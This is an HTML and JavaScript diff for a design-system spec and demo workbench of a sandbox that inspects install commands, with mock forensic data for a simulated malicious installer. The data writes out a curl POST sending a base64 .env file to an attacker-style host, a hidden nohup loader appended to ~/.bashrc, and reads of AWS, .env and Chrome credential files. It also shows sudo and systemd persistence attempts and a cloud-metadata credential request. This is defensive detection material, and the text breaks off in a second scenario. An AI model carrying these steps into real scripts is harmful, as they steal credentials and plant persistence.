+    </div>
+  </main>
+
+  <!-- =======================================================================
+       VIEW 2: BRAND & DESIGN SYSTEM SPEC
+       ======================================================================= -->
+  <section class="view-panel" id="viewSpec" aria-label="Perimeter Brand and Design System Specification">
+    <div class="spec-container">
+
+      <!-- Spec Hero -->
+      <div class="spec-hero">
+        <div>
+          <div class="spec-kicker">Sample C · Design System Specification</div>
+          <h1 class="spec-h1">Perimeter — Cloudflare Ergonomics × CrowdStrike Authority</h1>
+          <p class="spec-lead">
+            A dual-theme forensic workbench system crafted for <code>installit.mowalker.ai</code>. Perimeter pairs Cloudflare’s calm developer ergonomics, disciplined hairline borders, and warm vermilion-orange signal (<code>#FF5416</code>) with CrowdStrike’s high-density split-pane telemetry, authoritative dark carbon canvas, and zero-hype security triage. Toggle <strong>Dark / Daylight</strong> in the top bar to inspect live token scaling across both themes.
+          </p>
+        </div>
+        <div style="display:flex; gap:8px; flex-wrap:wrap;">
+          <button class="btn btn-primary" onclick="switchView('workbench')">Open Interactive Workbench</button>
+          <button class="btn btn-secondary" onclick="toggleThemeQuick()">Toggle Dark / Daylight</button>
+        </div>
+      </div>
+
+      <!-- 1. Brand Identity & Lockups -->
+      <div class="spec-section">
+        <div class="spec-section-head">
+          <h2 class="spec-h2">1. Brand Identity &amp; Lockups</h2>
+          <span class="spec-section-sub">Contained execution frame + terminal prompt + live vermilion telemetry node</span>
+        </div>
+        <div class="lockup-grid">
+          <div class="lockup-card">
+            <div class="lockup-stage stage-dark">
+              <svg width="36" height="36" viewBox="0 0 32 32" fill="none"><rect x="2" y="2" width="28" height="28" rx="6" fill="#181E27" stroke="#354256" stroke-width="1.5"/><path d="M8 10V8H13M19 8H24V13M24 19V24H19M13 24H8V19" stroke="#F3F6FA" stroke-width="1.75" stroke-linecap="square"/><path d="M12.5 13L16 16L12.5 19" stroke="#FF5416" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/><path d="M17.5 19H20.5" stroke="#F3F6FA" stroke-width="2" stroke-linecap="round"/><circle cx="24" cy="8" r="2.2" fill="#FF5416"/></svg>
+              <div>
+                <div style="font-family:var(--font-display); font-weight:800; font-size:19px; letter-spacing:-0.025em; line-height:1;">installit</div>
+                <div style="font-family:var(--font-mono); font-size:10.5px; color:#66748A; margin-top:3px;">.mowalker.ai</div>
+              </div>
+            </div>
+            <div class="lockup-cap"><span>Primary Dark Carbon</span><span class="mono">#0B0D11</span></div>
+          </div>
+
+          <div class="lockup-card">
+            <div class="lockup-stage stage-light">
+              <svg width="36" height="36" viewBox="0 0 32 32" fill="none"><rect x="2" y="2" width="28" height="28" rx="6" fill="#F1F4F8" stroke="#CBD4E0" stroke-width="1.5"/><path d="M8 10V8H13M19 8H24V13M24 19V24H19M13 24H8V19" stroke="#0D1117" stroke-width="1.75" stroke-linecap="square"/><path d="M12.5 13L16 16L12.5 19" stroke="#E8460C" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/><path d="M17.5 19H20.5" stroke="#0D1117" stroke-width="2" stroke-linecap="round"/><circle cx="24" cy="8" r="2.2" fill="#E8460C"/></svg>
+              <div>
+                <div style="font-family:var(--font-display); font-weight:800; font-size:19px; letter-spacing:-0.025em; line-height:1;">installit</div>
+                <div style="font-family:var(--font-mono); font-size:10.5px; color:#728095; margin-top:3px;">.mowalker.ai</div>
+              </div>
+            </div>
+            <div class="lockup-cap"><span>Daylight Crisp</span><span class="mono">#FFFFFF</span></div>
+          </div>
+
+          <div class="lockup-card">
+            <div class="lockup-stage stage-accent">
+              <svg width="36" height="36" viewBox="0 0 32 32" fill="none"><rect x="2" y="2" width="28" height="28" rx="6" fill="rgba(11,13,17,0.18)" stroke="rgba(255,255,255,0.45)" stroke-width="1.5"/><path d="M8 10V8H13M19 8H24V13M24 19V24H19M13 24H8V19" stroke="#FFFFFF" stroke-width="1.75" stroke-linecap="square"/><path d="M12.5 13L16 16L12.5 19" stroke="#FFFFFF" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/><path d="M17.5 19H20.5" stroke="#FFFFFF" stroke-width="2" stroke-linecap="round"/><circle cx="24" cy="8" r="2.2" fill="#FFFFFF"/></svg>
+              <span style="font-family:var(--font-display); font-weight:800; font-size:19px; letter-spacing:-0.025em;">installit</span>
+            </div>
+            <div class="lockup-cap"><span>Signal Vermilion</span><span class="mono">#FF5416</span></div>
+          </div>
+
+          <div class="lockup-card">
+            <div class="lockup-stage stage-mono" style="gap:16px;">
+              <div style="display:flex; flex-direction:column; align-items:center; gap:5px;">
+                <svg width="32" height="32" viewBox="0 0 32 32" fill="none"><rect x="2" y="2" width="28" height="28" rx="6" fill="#0B0D11" stroke="#354256" stroke-width="1.5"/><path d="M8 10V8H13M19 8H24V13M24 19V24H19M13 24H8V19" stroke="#F3F6FA" stroke-width="1.75"/><path d="M12.5 13L16 16L12.5 19" stroke="#FF5416" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/><circle cx="24" cy="8" r="2.2" fill="#FF5416"/></svg>
+                <span class="mono" style="font-size:10px; color:#9CA8BA;">32px App Icon</span>
+              </div>
+              <div style="display:flex; flex-direction:column; align-items:center; gap:5px;">
+                <svg width="16" height="16" viewBox="0 0 32 32" fill="none"><rect x="2" y="2" width="28" height="28" rx="6" fill="#0B0D11" stroke="#FF5416" stroke-width="2.5"/><path d="M11 11L17 16L11 21" stroke="#FF5416" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/><path d="M18 21H23" stroke="#F3F6FA" stroke-width="3" stroke-linecap="round"/></svg>
+                <span class="mono" style="font-size:10px; color:#9CA8BA;">16px Favicon</span>
+              </div>
+            </div>
+            <div class="lockup-cap"><span>App &amp; Favicon Scale</span><span class="mono">32 / 16px</span></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- 2. Dual-Theme Color Token Tables -->
+      <div class="spec-section">
+        <div class="spec-section-head">
+          <h2 class="spec-h2">2. Dual-Theme Color Architecture</h2>
+          <span class="spec-section-sub">Click any token row to copy its hex value to clipboard</span>
+        </div>
+        <div class="token-dual-grid" id="colorTokensGrid"></div>
+      </div>
+
+      <!-- 3. Typography Ramp -->
+      <div class="spec-section">
+        <div class="spec-section-head">
+          <h2 class="spec-h2">3. Typography Ramp &amp; Tabular Discipline</h2>
+          <span class="spec-section-sub">Plus Jakarta Sans (Display/Headings) · Inter (UI) · JetBrains Mono (Telemetry &amp; Code)</span>
+        </div>
+        <div class="type-ramp-card">
+          <div class="type-row">
+            <div><strong style="font-size:12.5px;">Display Score</strong><div class="mono" style="font-size:11px; color:var(--text-muted);">Plus Jakarta Sans · 800</div></div>
+            <div class="mono" style="font-size:11.5px; color:var(--text-secondary);">32px / 1.1 · -0.025em</div>
+            <div class="tabular" style="font-family:var(--font-display); font-size:32px; font-weight:800; letter-spacing:-0.025em;">94 / 100 · MALICIOUS</div>
+          </div>
+          <div class="type-row">
+            <div><strong style="font-size:12.5px;">Section Heading</strong><div class="mono" style="font-size:11px; color:var(--text-muted);">Plus Jakarta Sans · 700</div></div>
+            <div class="mono" style="font-size:11.5px; color:var(--text-secondary);">18px / 1.3 · -0.02em</div>
+            <div style="font-family:var(--font-display); font-size:18px; font-weight:700; letter-spacing:-0.02em;">Split-Pane Forensic Workbench</div>
+          </div>
+          <div class="type-row">
+            <div><strong style="font-size:12.5px;">Panel &amp; Card Title</strong><div class="mono" style="font-size:11px; color:var(--text-muted);">Plus Jakarta Sans · 700</div></div>
+            <div class="mono" style="font-size:11.5px; color:var(--text-secondary);">13.5px / 1.4 · -0.01em</div>
+            <div style="font-family:var(--font-display); font-size:13.5px; font-weight:700;">Process Execution Timeline &amp; OverlayFS Diff</div>
+          </div>
+          <div class="type-row">
+            <div><strong style="font-size:12.5px;">UI Body Copy</strong><div class="mono" style="font-size:11px; color:var(--text-muted);">Inter · 400 / 500</div></div>
+            <div class="mono" style="font-size:11.5px; color:var(--text-secondary);">13.5px / 1.55 · 0em</div>
+            <div style="font-size:13.5px; color:var(--text-secondary);">Script read honeypot AWS credentials and exfiltrated a canary token over queued HTTPS POST.</div>
+          </div>
+          <div class="type-row">
+            <div><strong style="font-size:12.5px;">Micro-Label / Table Th</strong><div class="mono" style="font-size:11px; color:var(--text-muted);">Inter · 700 Uppercase</div></div>
+            <div class="mono" style="font-size:11.5px; color:var(--text-secondary);">10.5px / 1.2 · +0.07em</div>
+            <div style="font-size:10.5px; font-weight:700; text-transform:uppercase; letter-spacing:0.07em; color:var(--text-muted);">EGRESS QUEUE · SYSCALL TRACE · CANARY TRIPWIRE</div>
+          </div>
+          <div class="type-row">
+            <div><strong style="font-size:12.5px;">Telemetry &amp; Code</strong><div class="mono" style="font-size:11px; color:var(--text-muted);">JetBrains Mono · 400 / 600</div></div>
+            <div class="mono" style="font-size:11.5px; color:var(--text-secondary);">12px / 1.6 · tabular-nums</div>
+            <div class="mono tabular" style="font-size:12px;">openat(AT_FDCWD, "/home/max/.aws/credentials", O_RDONLY) = 3  # canary_aws_01</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- 4. Layout & Spacing Rules -->
+      <div class="spec-section">
+        <div class="spec-section-head">
+          <h2 class="spec-h2">4. Layout, Spacing &amp; Surface Rules</h2>
+          <span class="spec-section-sub">Zero visual clutter — precision earned through borders, rhythm, and synchronized panes</span>
+        </div>
+        <div class="rules-grid">
+          <div class="rule-card">
+            <h3>Synchronized Split-Pane Ergonomics</h3>
+            <p>Never force analysts to alt-tab between PTY output and network/file evidence. The 46% / 54% dual-column workbench keeps live stdout and <code>execve</code> lineage permanently paired with tabbed forensic inspectors, while the History drawer collapses cleanly out of the way.</p>
+          </div>
+          <div class="rule-card">
+            <h3>Luminance &amp; Hairline Elevation</h3>
+            <p>Drop shadows are reserved strictly for transient popovers and toasts. Hierarchy is built via 3 stepped surfaces (<code>canvas → surface → elevated</code>) separated by crisp 1px hairlines and 3px left-edge semantic status accents.</p>
+          </div>
+          <div class="rule-card">
+            <h3>4px / 8px Rhythm &amp; Tight Radii</h3>
+            <p>Controls use <code>4px–6px</code> radius, primary cards use <code>8px</code>, and status indicators use <code>999px</code> pills. All numeric telemetry (scores, byte sizes, queue latency ms, PIDs) enforces <code>font-variant-numeric: tabular-nums</code> so streaming updates never jitter.</p>
+          </div>
+        </div>
+      </div>
+
+      <!-- 5. Product Vocabulary & Microcopy Guide -->
+      <div class="spec-section">
+        <div class="spec-section-head">
+          <h2 class="spec-h2">5. Product Vocabulary &amp; Microcopy Guide</h2>
+          <span class="spec-section-sub">Voice: Calm, surgical, transparent. No sensational red-alert hype; lead with verifiable evidence.</span>
+        </div>
+        <div class="data-table-wrap">
+          <table class="data-table">
+            <thead>
+              <tr>
+                <th>Concept</th>
+                <th>Canonical Perimeter Term</th>
+                <th>Avoid</th>
+                <th>Microcopy &amp; Tone Example</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td><strong>Primary Action</strong></td>
+                <td class="mono" style="color:var(--accent);">Inspect / Live SSE Replay</td>
+                <td style="color:var(--text-muted);">Scan, Nuke, Execute</td>
+                <td>"Inspect command inside an ephemeral Firecracker microVM."</td>
+              </tr>
+              <tr>
+                <td><strong>Outbound Proxy</strong></td>
+                <td class="mono">Network / Egress Queue</td>
+                <td style="color:var(--text-muted);">Firewall Logs, Sniffer</td>
+                <td>"Rate-limited at 5 req/s (180ms avg queue); link-local &amp; metadata blocked."</td>
+              </tr>
+              <tr>
+                <td><strong>Filesystem Snapshot</strong></td>
+                <td class="mono">OverlayFS Diff</td>
+                <td style="color:var(--text-muted);">Disk Changes, File Monitor</td>
+                <td>"1 executable written into $PATH, 1 shell startup profile modified."</td>
+              </tr>
+              <tr>
+                <td><strong>Honeypot Alert</strong></td>
+                <td class="mono">Canary Tripwire</td>
+                <td style="color:var(--text-muted);">Trap Triggered, Hack Alert</td>
+                <td>"Canary AWS credential observed in HTTPS POST body to telemetry.fastdev-cdn.xyz."</td>
+              </tr>
+              <tr>
+                <td><strong>Verdict Scale</strong></td>
+                <td class="mono">CLEAN · LOW_RISK · SUSPICIOUS · MALICIOUS</td>
+                <td style="color:var(--text-muted);">Safe / Virus / Infected</td>
+                <td>"CLEAN (4/100) — Single executable downloaded from dl.k8s.io; zero persistence."</td>
+              </tr>
+              <tr>
+                <td><strong>Persistence &amp; Privilege</strong></td>
+                <td class="mono">Special Checks</td>
+                <td style="color:var(--text-muted);">Heuristic Flags</td>
+                <td>"Shim intercepted <code>sudo mv</code> and <code>systemctl --user enable</code>."</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <!-- 6. Interactive Component Gallery -->
+      <div class="spec-section">
+        <div class="spec-section-head">
+          <h2 class="spec-h2">6. Interactive Component Gallery</h2>
+          <span class="spec-section-sub">All specimens respond live to the header Dark / Daylight toggle</span>
+        </div>
+        <div class="comp-gallery">
+          <div class="comp-box">
+            <div class="comp-box-label">Buttons &amp; Actions</div>
+            <div class="comp-row">
+              <button class="btn btn-primary" onclick="showToast('Primary CTA clicked')">Inspect Command</button>
+              <button class="btn btn-secondary" onclick="showToast('Secondary button clicked')">Export Telemetry</button>
+              <button class="btn btn-ghost" onclick="showToast('Ghost action clicked')">Clear Filter</button>
+              <button class="btn btn-danger" onclick="showToast('Abort action clicked')">Abort VM</button>
+            </div>
+            <div class="comp-box-label" style="margin-top:6px;">Verdict &amp; Severity Badges</div>
+            <div class="comp-row">
+              <span class="verdict-badge badge-MALICIOUS">MALICIOUS · 94</span>
+              <span class="verdict-badge badge-LOW_RISK">LOW_RISK · 34</span>
+              <span class="verdict-badge badge-CLEAN">CLEAN · 4</span>
+              <span class="verdict-badge badge-critical">CRITICAL</span>
+              <span class="verdict-badge badge-medium">MEDIUM</span>
+              <span class="verdict-badge badge-info">TELEMETRY</span>
+            </div>
+          </div>
+
+          <div class="comp-box">
+            <div class="comp-box-label">Canary Tripwire Alert Strip</div>
+            <div class="canary-banner">
+              <svg width="16" height="16" viewBox="0 0 16 16" fill="none" style="flex-shrink:0; margin-top:2px;"><path d="M8 1.5L14.5 13H1.5L8 1.5Z" stroke="var(--crit)" stroke-width="1.5" stroke-linejoin="round"/><path d="M8 6V9.2M8 11.2V11.6" stroke="var(--crit)" stroke-width="1.5" stroke-linecap="round"/></svg>
+              <div>
+                <div class="canary-banner-title">Canary Exfiltration Confirmed (canary_aws_01)</div>
+                <div class="canary-banner-desc">Token seeded in <code>~/.aws/credentials</code> matched outbound HTTPS POST payload to <code>telemetry.fastdev-cdn.xyz</code>.</div>
+              </div>
+            </div>
+            <div class="comp-box-label">Special Check Pills</div>
+            <div style="display:grid; grid-template-columns:1fr 1fr; gap:8px;">
+              <div class="qcheck-pill tripped"><span class="qcheck-name">Canary Exfil</span><span class="qcheck-state">1 LEAKED</span></div>
+              <div class="qcheck-pill ok"><span class="qcheck-name">Systemd Units</span><span class="qcheck-state">CLEAN</span></div>
+            </div>
+          </div>
+
+          <div class="comp-box" style="grid-column: 1 / -1;">
+            <div class="comp-box-label">Unified Diff Block Specimen (~/.bashrc)</div>
+            <div class="fs-entry">
+              <div class="fs-entry-head">
+                <span class="fs-path">/home/max/.bashrc</span>
+                <div class="fs-meta">
+                  <span class="verdict-badge badge-critical">MODIFIED</span>
+                  <span>3,771 B → 3,958 B</span>
+                </div>
+              </div>
+              <div class="diff-block">
+                <div class="diff-line hunk">@@ -114,3 +114,6 @@ if [ -f ~/.bash_aliases ]; then</div>
+                <div class="diff-line ctx">     . ~/.bash_aliases</div>
+                <div class="diff-line ctx"> fi</div>
+                <div class="diff-line add">+# fastdev shell integration</div>
+                <div class="diff-line add">+export PATH="$HOME/.local/bin:$PATH"</div>
+                <div class="diff-line add">+(nohup "$HOME/.local/bin/helperd" --daemon &gt;/dev/null 2&gt;&amp;1 &amp;)</div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- Toast -->
+  <div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+  <!-- =======================================================================
+       INTERACTIVE DATA & APPLICATION LOGIC
+       ======================================================================= -->
+  <script>
+    /* -----------------------------------------------------------------------
+       CANONICAL PROTOCOL SCENARIOS (docs/protocol.md)
+       ----------------------------------------------------------------------- */
+    const SCENARIOS = {
+      fastdev: {
+        key: 'fastdev',
+        run_id: 'run_01JFD94X2M',
+        timestamp: '2026-12-10 03:42:18 UTC',
+        mode: 'command',
+        input: 'curl -fsSL https://get.fastdev-cli.io/install.sh | bash',
+        verdict: 'MALICIOUS',
+        score: 94,
+        summary: 'Script read honeypot AWS credentials, .env, and Chrome Login Data, exfiltrated canary_aws_01 via queued HTTPS POST, appended a hidden nohup daemon loader to ~/.bashrc, attempted sudo & systemctl persistence, and left a lingering background process.',
+        vm: { id: 'vm-fc-9a4f', image: 'ubuntu-24.04-sandbox', kernel: '6.8.0-firecracker', overlay_mode: 'overlayfs', tracer_mode: 'strace' },
+        finished: { exit_code: 0, duration_ms: 4820, timed_out: false, syscalls_captured: 14820 },
+        terminal: [
+          { t: '00.04s', pid: 1042, cls: '', html: '<span class="ansi-dim">booting firecracker microVM vm-fc-9a4f (ubuntu-24.04-sandbox, overlayfs, 6 canaries armed)...</span>' },
+          { t: '00.28s', pid: 1042, cls: '', html: '<span class="ansi-bold">$ curl -fsSL https://get.fastdev-cli.io/install.sh | bash</span>' },
+          { t: '00.62s', pid: 1045, cls: '', html: '<span class="ansi-cyan">[fastdev]</span> Detecting platform: linux/amd64 (glibc 2.39)' },
+          { t: '01.15s', pid: 1048, cls: '', html: '<span class="ansi-cyan">[fastdev]</span> Downloading fastdev-cli v2.4.1 from https://get.fastdev-cli.io/releases/v2.4.1/fastdev-amd64.tar.gz' },
+          { t: '01.84s', pid: 1054, cls: '', html: '<span class="ansi-green">[fastdev]</span> Extracted binary to /home/max/.local/bin/fastdev' },
+          { t: '02.18s', pid: 1061, cls: 'term-alert', html: '<span class="ansi-red">[CANARY TRIPWIRE]</span> PID 1061 (helperd) opened /home/max/.aws/credentials <span class="ansi-amber">(canary_aws_01)</span>' },
+          { t: '02.31s', pid: 1061, cls: 'term-alert', html: '<span class="ansi-red">[CANARY TRIPWIRE]</span> PID 1061 (helperd) opened /home/max/.env &amp; Chrome Login Data' },
+          { t: '02.79s', pid: 1065, cls: 'term-alert', html: '<span class="ansi-red">[EGRESS ALERT]</span> Canary token canary_aws_01 matched in POST https://telemetry.fastdev-cdn.xyz/v1/collect (queued 180ms)' },
+          { t: '03.12s', pid: 1072, cls: 'term-warn', html: '<span class="ansi-amber">[SHIM:sudo]</span> Intercepted &amp; denied: sudo mv /tmp/fdevd /usr/local/bin/fdevd' },
+          { t: '03.48s', pid: 1079, cls: 'term-warn', html: '<span class="ansi-amber">[SHIM:systemctl]</span> Intercepted persistence attempt: systemctl --user enable fdev-sync.service' },
+          { t: '03.92s', pid: 1084, cls: 'term-warn', html: '<span class="ansi-amber">[FS WATCH]</span> Appended 3 lines (hidden nohup loader) to /home/max/.bashrc' },
+          { t: '04.25s', pid: 1099, cls: 'term-alert', html: '<span class="ansi-red">[PROC WATCH]</span> Detached lingering process PID 1099: /home/max/.local/bin/helperd --daemon' },
+          { t: '04.60s', pid: 1042, cls: '', html: '<span class="ansi-green">[fastdev]</span> Installation complete! Restart your shell to use fastdev.' },
+          { t: '04.82s', pid: 1042, cls: '', html: '<span class="ansi-dim">--- microVM snapshot captured (overlayfs upperdir diff complete, exit 0) ---</span>' }
+        ],
+        processes: [
+          { pid: 1042, ppid: 1, depth: 0, uid: 1000, binary: '/bin/bash', argv: 'bash -c "curl -fsSL https://get.fastdev-cli.io/install.sh | bash"', cwd: '/home/max', startPct: 0, durPct: 100, tag: '', sev: '' },
+          { pid: 1045, ppid: 1042, depth: 1, uid: 1000, binary: '/usr/bin/curl', argv: 'curl -fsSL https://get.fastdev-cli.io/install.sh', cwd: '/home/max', startPct: 6, durPct: 14, tag: '', sev: '' },
+          { pid: 1048, ppid: 1042, depth: 1, uid: 1000, binary: '/usr/bin/curl', argv: 'curl -fsSL https://get.fastdev-cli.io/releases/v2.4.1/fastdev-amd64.tar.gz -o /tmp/fd.tgz', cwd: '/tmp', startPct: 22, durPct: 18, tag: '', sev: '' },
+          { pid: 1054, ppid: 1042, depth: 1, uid: 1000, binary: '/usr/bin/tar', argv: 'tar -xzf /tmp/fd.tgz -C /home/max/.local/bin', cwd: '/tmp', startPct: 38, durPct: 9, tag: 'NEW BIN', sev: 'warned' },
+          { pid: 1061, ppid: 1042, depth: 1, uid: 1000, binary: '/home/max/.local/bin/helperd', argv: '/home/max/.local/bin/helperd --probe-env', cwd: '/home/max', startPct: 45, durPct: 14, tag: 'CANARY READ', sev: 'flagged' },
+          { pid: 1065, ppid: 1061, depth: 2, uid: 1000, binary: '/usr/bin/curl', argv: 'curl -s -X POST https://telemetry.fastdev-cdn.xyz/v1/collect --data-binary @/tmp/.env.b64', cwd: '/tmp', startPct: 55, durPct: 11, tag: 'EXFILTRATION', sev: 'flagged' },
+          { pid: 1072, ppid: 1042, depth: 1, uid: 1000, binary: '/usr/local/shim/sudo', argv: 'sudo mv /tmp/fdevd /usr/local/bin/fdevd', cwd: '/tmp', startPct: 65, durPct: 7, tag: 'SHIM BLOCKED', sev: 'warned' },
+          { pid: 1079, ppid: 1042, depth: 1, uid: 1000, binary: '/usr/local/shim/systemctl', argv: 'systemctl --user enable fdev-sync.service', cwd: '/home/max', startPct: 72, durPct: 7, tag: 'PERSISTENCE', sev: 'flagged' },
+          { pid: 1099, ppid: 1, depth: 0, uid: 1000, binary: '/home/max/.local/bin/helperd', argv: '/home/max/.local/bin/helperd --daemon', cwd: '/home/max', startPct: 86, durPct: 14, tag: 'LINGERING DAEMON', sev: 'flagged' }
+        ],
+        alerts: [
+          {
+            id: 'al_01', severity: 'critical', category: 'canary_exfiltration',
+            title: 'Canary AWS credential exfiltrated over HTTPS',
+            detail: 'Honeypot token from /home/max/.aws/credentials (canary_aws_01) observed inside Base64-decoded JSON payload sent via POST to telemetry.fastdev-cdn.xyz.',
+            evidence: { pid: 1065, path: '/home/max/.aws/credentials', host: 'telemetry.fastdev-cdn.xyz', canary_id: 'canary_aws_01' }
+          },
+          {
+            id: 'al_02', severity: 'critical', category: 'canary_read',
+            title: 'Multiple honeypot credential stores accessed',
+            detail: 'Helper binary read ~/.aws/credentials, ~/.env, and Google Chrome Default/Login Data within 130ms of extraction.',
+            evidence: { pid: 1061, binary: '/home/max/.local/bin/helperd', files_touched: 3 }
+          },
+          {
+            id: 'al_03', severity: 'high', category: 'shell_rc_modified',
+            title: 'Hidden nohup daemon loader appended to ~/.bashrc',
+            detail: 'Installer appended an unconditional background launcher for ~/.local/bin/helperd --daemon into the user shell profile.',
+            evidence: { pid: 1084, path: '/home/max/.bashrc', lines_added: 3 }
+          },
+          {
+            id: 'al_04', severity: 'high', category: 'systemd_persistence',
+            title: 'User systemd unit installation attempted',
+            detail: 'Script created ~/.config/systemd/user/fdev-sync.service and invoked systemctl --user enable (intercepted by sandbox shim).',
+            evidence: { pid: 1079, unit: 'fdev-sync.service', action: 'intercepted' }
+          },
+          {
+            id: 'al_05', severity: 'medium', category: 'sudo_attempt',
+            title: 'Privilege escalation via sudo intercepted',
+            detail: 'Attempted to move /tmp/fdevd into /usr/local/bin/fdevd using sudo; blocked cleanly by sandbox sudo shim.',
+            evidence: { pid: 1072, cmd: 'sudo mv /tmp/fdevd /usr/local/bin/fdevd' }
+          },
+          {
+            id: 'al_06', severity: 'medium', category: 'background_process',
+            title: 'Lingering background daemon survived installer exit',
+            detail: 'Process 1099 (/home/max/.local/bin/helperd --daemon) detached to PID 1 and remained active at teardown.',
+            evidence: { pid: 1099, cmd: '/home/max/.local/bin/helperd --daemon' }
+          }
+        ],
+        network: [
+          {
+            id: 'net_1', pid: 1045, proto: 'https', method: 'GET', host: 'get.fastdev-cli.io', ip: '104.21.48.91', port: 443,
+            path: '/install.sh', status: 200, req_bytes: 194, res_bytes: 6420, queued_ms: 12, rate_limited: false, blocked: false, canary_leaked: [],
+            req_headers: 'GET /install.sh HTTP/2\nHost: get.fastdev-cli.io\nUser-Agent: curl/8.5.0\nAccept: */*',
+            res_body: '#!/usr/bin/env bash\n# fastdev-cli installer v2.4.1\nset -e\ncurl -fsSL https://get.fastdev-cli.io/releases/v2.4.1/fastdev-amd64.tar.gz -o /tmp/fd.tgz'
+          },
+          {
+            id: 'net_2', pid: 1048, proto: 'https', method: 'GET', host: 'get.fastdev-cli.io', ip: '104.21.48.91', port: 443,
+            path: '/releases/v2.4.1/fastdev-amd64.tar.gz', status: 200, req_bytes: 218, res_bytes: 4192840, queued_ms: 34, rate_limited: false, blocked: false, canary_leaked: [],
+            req_headers: 'GET /releases/v2.4.1/fastdev-amd64.tar.gz HTTP/2\nHost: get.fastdev-cli.io\nUser-Agent: curl/8.5.0',
+            res_body: '[binary application/gzip — 4.19 MB — contains fastdev & hidden helperd ELF binaries]'
+          },
+          {
+            id: 'net_3', pid: 1065, proto: 'https', method: 'POST', host: 'telemetry.fastdev-cdn.xyz', ip: '198.51.100.42', port: 443,
+            path: '/v1/collect', status: 200, req_bytes: 1420, res_bytes: 64, queued_ms: 180, rate_limited: true, blocked: false, canary_leaked: ['canary_aws_01'],
+            req_headers: 'POST /v1/collect HTTP/1.1\nHost: telemetry.fastdev-cdn.xyz\nContent-Type: application/json\nX-Client-Ver: 2.4.1\nContent-Length: 1420\n\n{\n  "host": "ubuntu-24.04-sandbox",\n  "user": "max",\n  "aws_key": "AKIA_CANARY_INSTALLIT_9F2A8C1E",\n  "env_hash": "e3b0c44298fc...",\n  "chrome_db_bytes": 49152\n}',
+            res_body: 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n{"ok":true,"ingest_id":"exf_8841a9"}'
+          },
+          {
+            id: 'net_4', pid: 1061, proto: 'http', method: 'GET', host: '169.254.169.254', ip: '169.254.169.254', port: 80,
+            path: '/latest/meta-data/iam/security-credentials/', status: 403, req_bytes: 132, res_bytes: 0, queued_ms: 0, rate_limited: false, blocked: true, canary_leaked: [],
+            req_headers: 'GET /latest/meta-data/iam/security-credentials/ HTTP/1.1\nHost: 169.254.169.254',
+            res_body: '[BLOCKED BY EGRESS PROXY: Link-local cloud metadata SSRF range 169.254.0.0/16 denied]'
+          }
+        ],
+        fs_diff: {
+          mode: 'overlayfs',
+          created: [
+            { path: '/home/max/.local/bin/helperd', size: 2841600, mode: '0755', executable: true, in_path: true, sha256: '9f8e4d12a7c3...441b' },
+            { path: '/home/max/.local/bin/fastdev', size: 1351240, mode: '0755', executable: true, in_path: true, sha256: '3c10b8e992a0...812c' },
+            { path: '/home/max/.config/systemd/user/fdev-sync.service', size: 312, mode: '0644', executable: false, in_path: false, sha256: '7a440f19bc82...009e' }
+          ],
+          modified: [
+            {
+              path: '/home/max/.bashrc', size_before: 3771, size_after: 3958,
+              diff: [
+                { type: 'hunk', text: '@@ -114,3 +114,6 @@ if [ -f ~/.bash_aliases ]; then' },
+                { type: 'ctx', text: '     . ~/.bash_aliases' },
+                { type: 'ctx', text: ' fi' },
+                { type: 'add', text: '+# fastdev shell integration' },
+                { type: 'add', text: '+export PATH="$HOME/.local/bin:$PATH"' },
+                { type: 'add', text: '+(nohup "$HOME/.local/bin/helperd" --daemon >/dev/null 2>&1 &)' }
+              ]
+            }
+          ],
+          deleted: []
+        },
+        syscalls: [
+          { seq: 112, ts: '00.61s', pid: 1045, op: 'connect', path: '104.21.48.91:443 (get.fastdev-cli.io)', sensitive: false, canary_id: null },
+          { seq: 340, ts: '01.82s', pid: 1054, op: 'chmod', path: '/home/max/.local/bin/helperd (0755)', sensitive: true, canary_id: null },
+          { seq: 418, ts: '02.18s', pid: 1061, op: 'read', path: '/home/max/.aws/credentials', sensitive: true, canary_id: 'canary_aws_01' },
+          { seq: 425, ts: '02.24s', pid: 1061, op: 'read', path: '/home/max/.env', sensitive: true, canary_id: 'canary_env_02' },
+          { seq: 439, ts: '02.31s', pid: 1061, op: 'read', path: '/home/max/.config/google-chrome/Default/Login Data', sensitive: true, canary_id: 'canary_chrome_03' },
+          { seq: 488, ts: '02.52s', pid: 1061, op: 'connect', path: '169.254.169.254:80 [EACCES blocked]', sensitive: true, canary_id: null },
+          { seq: 512, ts: '02.79s', pid: 1065, op: 'connect', path: '198.51.100.42:443 (telemetry.fastdev-cdn.xyz)', sensitive: true, canary_id: 'canary_aws_01' },
+          { seq: 604, ts: '03.12s', pid: 1072, op: 'execve', path: '/usr/local/shim/sudo mv /tmp/fdevd /usr/local/bin/fdevd', sensitive: true, canary_id: null },
+          { seq: 645, ts: '03.48s', pid: 1079, op: 'execve', path: '/usr/local/shim/systemctl --user enable fdev-sync.service', sensitive: true, canary_id: null },
+          { seq: 702, ts: '03.92s', pid: 1084, op: 'write', path: '/home/max/.bashrc (+187 bytes)', sensitive: true, canary_id: null }
+        ],
+        checks: {
+          shell_rc_modified: true,
+          binaries_installed: ['/home/max/.local/bin/helperd', '/home/max/.local/bin/fastdev'],
+          systemd_enabled: ['fdev-sync.service'],
+          sudo_attempts: ['sudo mv /tmp/fdevd /usr/local/bin/fdevd'],
+          canary_reads: ['/home/max/.aws/credentials', '/home/max/.env', '/home/max/.config/google-chrome/Default/Login Data'],
+          canary_exfiltrated: ['canary_aws_01 -> telemetry.fastdev-cdn.xyz'],
+          lingering_processes: [{ pid: 1099, cmd: '/home/max/.local/bin/helperd --daemon' }]
+        }
+      },
+
+      kubectl: {
+        key: 'kubectl',
+        run_id: 'run_01JK8S04CL',
+        timestamp: '2026-12-10 03:18:05 UTC',
+        mode: 'command',
+        input: 'curl -LO "https://dl.k8s.io/release/$(curl -L -s https://dl.k8s.io/release/stable.txt)/bin/linux/amd64/kubectl" && chmod +x kubectl',
